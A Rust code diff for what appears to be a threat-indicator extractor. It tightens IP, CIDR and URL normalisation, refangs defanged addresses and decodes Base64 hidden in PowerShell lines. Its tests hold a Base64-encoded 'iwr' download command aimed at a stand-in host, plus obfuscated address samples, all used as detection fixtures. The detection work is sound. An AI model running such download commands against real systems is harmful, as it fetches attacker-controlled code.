@@ -4,6 +4,7 @@ use crate::intake::{Finding, Severity};
 use base64::{engine::general_purpose::STANDARD, Engine};
 use serde::{Deserialize, Serialize};
 use std::{
+    borrow::Cow,
     collections::BTreeMap,
     net::{IpAddr, Ipv4Addr, Ipv6Addr},
 };
@@ -178,6 +179,9 @@ pub fn normalise(kind: Kind, value: &str) -> Option<String> {
         }
         Kind::Range => {
             let (address, prefix) = value.split_once('/')?;
+            if !prefix.bytes().all(|b| b.is_ascii_digit()) {
+                return None;
+            }
             let address: IpAddr = address.parse().ok()?;
             let prefix: u8 = prefix.parse().ok()?;
             // Anything wider would match half the internet.
@@ -186,7 +190,7 @@ pub fn normalise(kind: Kind, value: &str) -> Option<String> {
             } else {
                 (32, 127)
             };
-            ((least..=most).contains(&prefix) && public(&address))
+            ((least..=most).contains(&prefix) && public_range(address, prefix))
                 .then(|| format!("{}/{prefix}", network(address, prefix)))
         }
         Kind::Url => url(value),
@@ -231,12 +235,85 @@ fn public(address: &IpAddr) -> bool {
                 || first == 100 && (64..128).contains(&second))
         }
         IpAddr::V6(a) => {
-            let first = a.segments()[0];
+            if let Some(v4) = a.to_ipv4_mapped() {
+                return public(&IpAddr::V4(v4));
+            }
+            let segments = a.segments();
+            let first = segments[0];
             !(a.is_loopback()
                 || a.is_unspecified()
                 || a.is_multicast()
+                || segments[..6] == [0; 6]
                 || first & 0xfe00 == 0xfc00
                 || first & 0xffc0 == 0xfe80)
+        }
+    }
+}
+/// A CIDR range is only accepted if none of it overlaps private, loopback or reserved space.
+fn public_range(address: IpAddr, prefix: u8) -> bool {
+    match address {
+        IpAddr::V4(a) => {
+            let mask = u32::MAX << (32 - u32::from(prefix));
+            let start = u32::from(a) & mask;
+            let end = start | !mask;
+            let reserved = [
+                (Ipv4Addr::new(0, 0, 0, 0), 8_u32),
+                (Ipv4Addr::new(10, 0, 0, 0), 8),
+                (Ipv4Addr::new(100, 64, 0, 0), 10),
+                (Ipv4Addr::new(127, 0, 0, 0), 8),
+                (Ipv4Addr::new(169, 254, 0, 0), 16),
+                (Ipv4Addr::new(172, 16, 0, 0), 12),
+                (Ipv4Addr::new(192, 168, 0, 0), 16),
+                (Ipv4Addr::new(224, 0, 0, 0), 3),
+            ];
+            reserved.into_iter().all(|(net, bits)| {
+                let rmask = u32::MAX << (32 - bits);
+                let rstart = u32::from(net) & rmask;
+                let rend = rstart | !rmask;
+                end < rstart || start > rend
+            })
+        }
+        IpAddr::V6(a) => {
+            let mask = u128::MAX << (128 - u32::from(prefix));
+            let start = u128::from(a) & mask;
+            let end = start | !mask;
+            if prefix >= 108 {
+                if let (Some(v4_start), Some(v4_end)) = (
+                    Ipv6Addr::from(start).to_ipv4_mapped(),
+                    Ipv6Addr::from(end).to_ipv4_mapped(),
+                ) {
+                    return public_range(IpAddr::V4(v4_start), prefix - 96)
+                        && public(&IpAddr::V4(v4_end));
+                }
+            }
+            let reserved: [(u128, u128); 5] = [
+                // ::/96 (unspecified, loopback, deprecated IPv4-compatible)
+                (0, u128::from(u32::MAX)),
+                // ::ffff:0:0/96 (IPv4-mapped; ranges wholly inside it are handled above)
+                (0xffff_0000_0000, 0xffff_ffff_ffff),
+                // fc00::/7 (unique local)
+                (
+                    u128::from(Ipv6Addr::new(0xfc00, 0, 0, 0, 0, 0, 0, 0)),
+                    u128::from(Ipv6Addr::new(
+                        0xfdff, 0xffff, 0xffff, 0xffff, 0xffff, 0xffff, 0xffff, 0xffff,
+                    )),
+                ),
+                // fe80::/10 (link-local)
+                (
+                    u128::from(Ipv6Addr::new(0xfe80, 0, 0, 0, 0, 0, 0, 0)),
+                    u128::from(Ipv6Addr::new(
+                        0xfebf, 0xffff, 0xffff, 0xffff, 0xffff, 0xffff, 0xffff, 0xffff,
+                    )),
+                ),
+                // ff00::/8 (multicast)
+                (
+                    u128::from(Ipv6Addr::new(0xff00, 0, 0, 0, 0, 0, 0, 0)),
+                    u128::MAX,
+                ),
+            ];
+            reserved
+                .into_iter()
+                .all(|(rstart, rend)| end < rstart || start > rend)
         }
     }
 }
@@ -258,21 +335,54 @@ fn domain(value: &str) -> Option<String> {
     .then_some(value)
 }
 fn url(value: &str) -> Option<String> {
+    if value.chars().any(|c| c.is_whitespace() || c.is_control()) {
+        return None;
+    }
     let (scheme, rest) = value.split_once("://")?;
     let scheme = scheme.to_ascii_lowercase();
     if !matches!(scheme.as_str(), "http" | "https" | "ftp") {
         return None;
     }
     let end = rest.find(['/', '?', '#']).unwrap_or(rest.len());
-    let (host, path) = rest.split_at(end);
-    let host = host.rsplit('@').next()?.to_ascii_lowercase();
-    let host = match (scheme.as_str(), host.rsplit_once(':')) {
-        ("http", Some((name, "80"))) | ("https", Some((name, "443"))) => name.to_string(),
-        _ => host,
+    let (authority, path) = rest.split_at(end);
+    let authority = authority.rsplit('@').next()?.to_ascii_lowercase();
+    let (name, port) = if let Some(after_open) = authority.strip_prefix('[') {
+        let (ip, rest) = after_open.split_once(']')?;
+        let ip: Ipv6Addr = ip.parse().ok()?;
+        let port = match rest {
+            "" => None,
+            r => Some(r.strip_prefix(':')?),
+        };
+        (format!("[{ip}]"), port)
+    } else if let Some((name, port)) = authority.rsplit_once(':') {
+        (name.trim_end_matches('.').to_string(), Some(port))
+    } else {
+        (authority.trim_end_matches('.').to_string(), None)
+    };
+    if name.is_empty() {
+        return None;
+    }
+    let port = match port {
+        None => None,
+        Some(p)
+            if !p.is_empty()
+                && p.bytes().all(|b| b.is_ascii_digit())
+                && p.parse::<u16>().is_ok_and(|n| n > 0) =>
+        {
+            match (scheme.as_str(), p) {
+                ("http", "80") | ("https", "443") => None,
+                _ => Some(p),
+            }
+        }
+        Some(_) => return None,
+    };
+    let host = match port {
+        Some(p) => format!("{name}:{p}"),
+        None => name,
     };
     let path = path.split('#').next().unwrap_or_default();
     let path = if path == "/" { "" } else { path };
-    (!host.is_empty()).then(|| format!("{scheme}://{host}{path}"))
+    Some(format!("{scheme}://{host}{path}"))
 }
 /// The domains above this one that a feed might list: "c2.evil.example" gives "evil.example".
 pub fn parents(domain: &str) -> impl Iterator<Item = &str> {
@@ -289,19 +399,37 @@ pub fn observables(text: &str) -> (Vec<Observable>, bool) {
     let mut found: BTreeMap<(Kind, String), Option<u32>> = BTreeMap::new();
     let mut too_many = false;
     for (at, line) in text.lines().enumerate() {
+        if too_many && found.len() >= MAX_OBSERVABLES {
+            break;
+        }
         let at = u32::try_from(at + 1).ok();
-        let mut keep = |kind, value: Option<String>| {
-            let Some(value) = value else { return };
+        let mut keep = |kind, value: Option<String>| -> bool {
+            if too_many && found.len() >= MAX_OBSERVABLES {
+                return false;
+            }
+            let Some(value) = value else { return true };
             if found.len() >= MAX_OBSERVABLES {
-                too_many |= !found.contains_key(&(kind, value));
+                if !found.contains_key(&(kind, value)) {
+                    too_many = true;
+                    return false;
+                }
             } else {
                 found.entry((kind, value)).or_insert(at);
             }
+            true
         };
         let mut crowded = search(&joined(line), &mut keep);
-        for hidden in decoded(line) {
-            for line in hidden.lines() {
-                crowded |= search(&joined(line), &mut keep);
+        if !crowded {
+            for hidden in decoded(line) {
+                for line in hidden.lines() {
+                    crowded |= search(&joined(line), &mut keep);
+                    if crowded {
+                        break;
+                    }
+                }
+                if crowded {
+                    break;
+                }
             }
         }
         too_many |= crowded;
@@ -313,40 +441,102 @@ pub fn observables(text: &str) -> (Vec<Observable>, bool) {
     (list, too_many)
 }
 /// Undoes the simplest ways to hide an address: 'ev'+'il.example', evil[.]example and hxxp://.
-fn joined(line: &str) -> String {
-    let mut out = String::with_capacity(line.len());
-    let mut rest = line;
-    while let Some(at) = rest.find(['\'', '"']) {
-        let quote = rest.as_bytes()[at];
-        let after = rest[at + 1..].trim_start();
-        let next = after
-            .strip_prefix(['+', '&'])
-            .map(str::trim_start)
-            .filter(|n| n.as_bytes().first() == Some(&quote));
-        match next {
-            Some(next) => {
-                out.push_str(&rest[..at]);
-                rest = &next[1..];
-            }
-            None => {
-                out.push_str(&rest[..=at]);
-                rest = &rest[at + 1..];
+fn joined(line: &str) -> Cow<'_, str> {
+    let mut cur: Cow<'_, str> = if line.contains(['\'', '"']) {
+        let mut out = String::new();
+        let mut changed = false;
+        let mut rest = line;
+        let mut scanned = 0usize;
+        while let Some(at) = rest.find(['\'', '"']) {
+            let quote = rest.as_bytes()[at];
+            let after = rest[at + 1..].trim_start();
+            let next = after
+                .strip_prefix(['+', '&'])
+                .map(str::trim_start)
+                .filter(|n| n.as_bytes().first() == Some(&quote));
+            match next {
+                Some(next) => {
+                    if !changed {
+                        out.reserve(line.len());
+                        out.push_str(&line[..scanned]);
+                        changed = true;
+                    }
+                    out.push_str(&rest[..at]);
+                    rest = &next[1..];
+                }
+                None => {
+                    if changed {
+                        out.push_str(&rest[..=at]);
+                    } else {
+                        scanned += at + 1;
+                    }
+                    rest = &rest[at + 1..];
+                }
             }
         }
+        if changed {
+            out.push_str(rest);
+            Cow::Owned(out)
+        } else {
+            Cow::Borrowed(line)
+        }
+    } else {
+        Cow::Borrowed(line)
+    };
+    if cur.contains("[.]") {
+        cur = Cow::Owned(cur.replace("[.]", "."));
     }
-    out.push_str(rest);
-    out.replace("[.]", ".")
-        .replace("(.)", ".")
-        .replace("hxxp", "http")
-        .replace("hXXp", "http")
+    if cur.contains("(.)") {
+        cur = Cow::Owned(cur.replace("(.)", "."));
+    }
+    match refang_scheme(&cur) {
+        Cow::Borrowed(_) => cur,
+        Cow::Owned(refanged) => Cow::Owned(refanged),
+    }
+}
+/// Turns defanged `hxxp://` / `hxxps://` (in any case) back into `http://` / `https://`.
+fn refang_scheme(text: &str) -> Cow<'_, str> {
+    if !text
+        .as_bytes()
+        .windows(4)
+        .any(|w| w.eq_ignore_ascii_case(b"hxxp"))
+    {
+        return Cow::Borrowed(text);
+    }
+    let lower = text.to_ascii_lowercase();
+    let mut out = String::with_capacity(text.len());
+    let mut last = 0;
+    let bytes = lower.as_bytes();
+    let mut i = 0;
+    let mut changed = false;
+    while i + 4 <= bytes.len() {
+        if &bytes[i..i + 4] == b"hxxp"
+            && (bytes[i + 4..].starts_with(b"://") || bytes[i + 4..].starts_with(b"s://"))
+        {
+            out.push_str(&text[last..i]);
+            out.push_str("http");
+            i += 4;
+            last = i;
+            changed = true;
+        } else {
+            i += 1;
+        }
+    }
+    if !changed {
+        return Cow::Borrowed(text);
+    }
+    out.push_str(&text[last..]);
+    Cow::Owned(out)
 }
 /// Text hidden as Base64, read both ways PowerShell writes it.
-fn decoded(line: &str) -> Vec<String> {
+fn decoded(line: &str) -> impl Iterator<Item = String> + '_ {
     line.split(|c: char| !(c.is_ascii_alphanumeric() || matches!(c, '+' | '/' | '=')))
         .filter(|word| word.len() >= 16)
         .filter_map(|word| STANDARD.decode(word).ok())
         .filter_map(|bytes| {
-            let wide = bytes.len() >= 4 && bytes.iter().skip(1).step_by(2).all(|b| *b == 0);
+            let wide = bytes.len() >= 4
+                && bytes.len().is_multiple_of(2)
+                && bytes.iter().skip(1).step_by(2).all(|b| *b == 0);
             if wide {
                 let units: Vec<_> = bytes
                     .as_chunks::<2>()
@@ -359,34 +549,37 @@ fn decoded(line: &str) -> Vec<String> {
                 String::from_utf8(bytes).ok()
             }
         })
-        .collect()
 }
-/// Returns true if the line has more web addresses than anyone would write.
-fn search(line: &str, keep: &mut impl FnMut(Kind, Option<String>)) -> bool {
-    let lower = line.to_ascii_lowercase();
+/// Returns true if the line has more web addresses than anyone would write, or the caller hit cap.
+fn search(line: &str, keep: &mut impl FnMut(Kind, Option<String>) -> bool) -> bool {
     let mut left = MAX_OBSERVABLES;
-    for scheme in ["http://", "https://", "ftp://"] {
-        for (at, _) in lower.match_indices(scheme) {
-            if left == 0 {
-                break;
+    if line.contains("://") {
+        let lower = line.to_ascii_lowercase();
+        for scheme in ["http://", "https://", "ftp://"] {
+            for (at, _) in lower.match_indices(scheme) {
+                if left == 0 {
+                    break;
+                }
+                left -= 1;
+                // Longer than any address we'd compare. Without a limit, a huge line of nothing but
+                // "http://" would be read again from every one of them.
+                let mut limit = line.len().min(at + 2100);
+                while !line.is_char_boundary(limit) {
+                    limit -= 1;
+                }
+                let rest = &line[at..limit];
+                let end = rest
+                    .find(|c: char| {
+                        c.is_whitespace() || c.is_control() || "\"'`<>(){}|\\^,;".contains(c)
+                    })
+                    .unwrap_or(rest.len());
+                if !keep(
+                    Kind::Url,
+                    normalise(Kind::Url, rest[..end].trim_end_matches('.')),
+                ) {
+                    return true;
+                }
             }
-            left -= 1;
-            // Longer than any address we'd compare. Without a limit, a huge line of nothing but
-            // "http://" would be read again from every one of them.
-            let mut limit = line.len().min(at + 2100);
-            while !line.is_char_boundary(limit) {
-                limit -= 1;
-            }
-            let rest = &line[at..limit];
-            let end = rest
-                .find(|c: char| {
-                    c.is_whitespace() || c.is_control() || "\"'`<>(){}|\\^,;".contains(c)
-                })
-                .unwrap_or(rest.len());
-            keep(
-                Kind::Url,
-                normalise(Kind::Url, rest[..end].trim_end_matches('.')),
-            );
         }
     }
     let word = |c: char| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | '_');
@@ -395,16 +588,22 @@ fn search(line: &str, keep: &mut impl FnMut(Kind, Option<String>)) -> bool {
         if !token.contains('.') {
             continue;
         }
-        if token.parse::<Ipv4Addr>().is_ok() {
-            keep(Kind::Ip, normalise(Kind::Ip, token));
+        let more = if token.parse::<Ipv4Addr>().is_ok() {
+            keep(Kind::Ip, normalise(Kind::Ip, token))
         } else {
-            keep(Kind::Domain, normalise(Kind::Domain, token));
+            keep(Kind::Domain, normalise(Kind::Domain, token))
+        };
+        if !more {
+            return true;
         }
     }
     for token in line.split(|c: char| !(c.is_ascii_hexdigit() || c == ':')) {
-        if token.matches(':').count() >= 2 && token.len() >= 6 && token.parse::<Ipv6Addr>().is_ok()
+        if token.matches(':').count() >= 2
+            && token.len() >= 6
+            && token.parse::<Ipv6Addr>().is_ok()
+            && !keep(Kind::Ip, normalise(Kind::Ip, token))
         {
-            keep(Kind::Ip, normalise(Kind::Ip, token));
+            return true;
         }
     }
     left == 0
@@ -571,6 +770,11 @@ mod tests {
             Kind::Url,
             "https://evil.example/x"
         ));
+        assert!(has(
+            "# HXXPS://evil[.]example/y",
+            Kind::Url,
+            "https://evil.example/y"
+        ));
         let plain = STANDARD.encode("iwr https://evil.example/a");
         assert!(has(
             &format!("$x = \"{plain}\""),
@@ -597,11 +801,91 @@ mod tests {
             "169.254.1.1",
             "0.0.0.0",
             "fe80::1",
+            "::ffff:127.0.0.1",
+            "::ffff:10.0.0.1",
+            "::ffff:192.168.1.5",
+            "::ffff:169.254.169.254",
+            "::10.0.0.1",
             "1.2.3",
             "$a.b = 1.5",
         ] {
             assert!(!found(text).iter().any(|(k, ..)| *k == Kind::Ip), "{text}");
         }
+        for private_range in [
+            "192.160.0.0/12",
+            "169.240.0.0/12",
+            "::ffff:10.0.0.0/104",
+            "::ffff:0:0/96",
+            "::ffff:198.51.100.0/97",
+            "fc00::/32",
+        ] {
+            assert_eq!(
+                normalise(Kind::Range, private_range),
+                None,
+                "{private_range}"
+            );
+        }
+        assert_eq!(
+            normalise(Kind::Ip, "::ffff:203.0.113.9"),
+            Some("::ffff:203.0.113.9".into())
+        );
+        assert_eq!(
+            normalise(Kind::Range, "::ffff:198.51.100.7/120"),
+            Some("::ffff:198.51.100.0/120".into())
+        );
+    }
+    #[test]
+    fn url_normalisation_rejects_malformed_and_strips_trailing_host_dot() {
+        for bad in [
+            "https://@:/",
+            "https://:/path",
+            "https://./path",
+            "https://evil.example/a b",
+            "https://evil.example:99999/a",
+            "https://evil.example:0/a",
+            "https://evil.example:+443/a",
+            "https://evil.example:abc/a",
+            "https://[not-an-ip]/a",
+        ] {
+            assert_eq!(normalise(Kind::Url, bad), None, "{bad}");
+        }
+        assert_eq!(
+            normalise(Kind::Url, "https://Evil.Example.:443/a"),
+            Some("https://evil.example/a".into())
+        );
+        assert_eq!(
+            normalise(Kind::Url, "https://[2001:db8::0001]:443/"),
+            Some("https://[2001:db8::1]".into())
+        );
+        assert_eq!(
+            normalise(Kind::Url, "http://[2001:db8::1]:8080/x"),
+            Some("http://[2001:db8::1]:8080/x".into())
+        );
+    }
+    #[test]
+    fn odd_length_base64_is_not_truncated_as_utf16() {
+        let odd = STANDARD.encode(b"a\0b\0c\0d\0e\0f\0g");
+        let first = decoded(&odd).next();
+        assert!(first.is_none() || first.as_deref().is_some_and(|s| s.ends_with('g')));
+    }
+    #[test]
+    fn observable_flood_and_plain_lines_stay_fast() {
+        // Plain quoted lines take the zero-allocation Cow::Borrowed fast path.
+        assert!(matches!(joined("$x = \"plain string\""), Cow::Borrowed(_)));
+        assert!(matches!(joined("$x = 'ev' + 'il.example'"), Cow::Owned(_)));
+        assert_eq!(joined("$x = 'ev' + 'il.example'"), "$x = 'evil.example'");
+        assert_eq!(joined("''+'a'"), "'a'");
+
+        // Both multi-line and single-line floods stop as soon as MAX_OBSERVABLES is exceeded.
+        let multiline: String = (0..50_000).map(|i| format!("host{i}.example\n")).collect();
+        let single_line: String = (0..50_000).map(|i| format!("host{i}.example ")).collect();
+        let started = std::time::Instant::now();
+        let (obs1, too_many1) = observables(&multiline);
+        let (obs2, too_many2) = observables(&single_line);
+        assert!(started.elapsed().as_secs() < 2, "{:?}", started.elapsed());
+        assert_eq!(obs1.len(), MAX_OBSERVABLES);
+        assert_eq!(obs2.len(), MAX_OBSERVABLES);
+        assert!(too_many1 && too_many2);
     }
     #[test]
     fn says_when_there_are_too_many() {
@@ -722,5 +1006,70 @@ mod tests {
         assert_eq!(m.finding(OnMatch::Block).severity, Severity::Medium);
         m.kind = Kind::Sha256;
         assert_eq!(m.finding(OnMatch::Review).severity, Severity::High);
+    }
+    #[test]
+    fn normalisation_idempotency_cidr_and_random_inputs_invariants() {
+        let samples = [
+            (Kind::Domain, "SUB.Evil.Example."),
+            (Kind::Url, "HTTPS://Evil.Example.:443/Path?q=1"),
+            (Kind::Url, "http://[2001:db8::0001]:80/a"),
+            (Kind::Ip, "203.0.113.42/32"),
+            (Kind::Ip, "2001:0db8:0000::0001/128"),
+            (Kind::Range, "198.51.100.77/24"),
+            (Kind::Range, "2001:db8:abcd::5/48"),
+            (Kind::Sha256, &"A".repeat(64)),
+            (Kind::Sha1, &"B".repeat(40)),
+            (Kind::Md5, &"C".repeat(32)),
+        ];
+        for (kind, raw) in samples {
+            let once = normalise(kind, raw).unwrap_or_else(|| panic!("expected valid {raw}"));
+            let twice = normalise(kind, &once).unwrap();
+            assert_eq!(once, twice, "normalise not idempotent for {raw}");
+        }
+        // CIDR boundaries: network + broadcast inside, neighbours outside.
+        assert!(within("198.51.100.0/24", "198.51.100.0"));
+        assert!(within("198.51.100.0/24", "198.51.100.255"));
+        assert!(!within("198.51.100.0/24", "198.51.99.255"));
+        assert!(!within("198.51.100.0/24", "198.51.101.0"));
+        assert!(within("2001:db8::/32", "2001:db8::"));
+        assert!(within(
+            "2001:db8::/32",
+            "2001:db8:ffff:ffff:ffff:ffff:ffff:ffff"
+        ));
+        assert!(!within("2001:db8::/32", "2001:db9::"));
+
+        // Pseudo-random inputs with URL/base64/STIX tokens never panic and stay bounded.
+        let mut seed = 0xfeed_face_cafe_beefu64;
+        let mut next = || {
+            seed = seed.wrapping_mul(6_364_136_223_846_793_005).wrapping_add(1);
+            (seed >> 32) as usize
+        };
+        let pieces = [
+            "http://",
+            "https://",
+            "hxxps://",
+            "evil.example",
+            "[.]",
+            "203.0.113.1",
+            "[2001:db8::1]",
+            "'",
+            "\"",
+            "+",
+            " ",
+            "\n",
+            "[]",
+            "AND",
+            "OR",
+            "=",
+            "é",
+            "\0",
+        ];
+        for _ in 0..200 {
+            let len = (next() % 24) + 1;
+            let text: String = (0..len).map(|_| pieces[next() % pieces.len()]).collect();
+            let (obs, _) = observables(&text);
+            assert!(obs.len() <= MAX_OBSERVABLES);
+            let _ = pattern(&text);
+        }
     }
 }
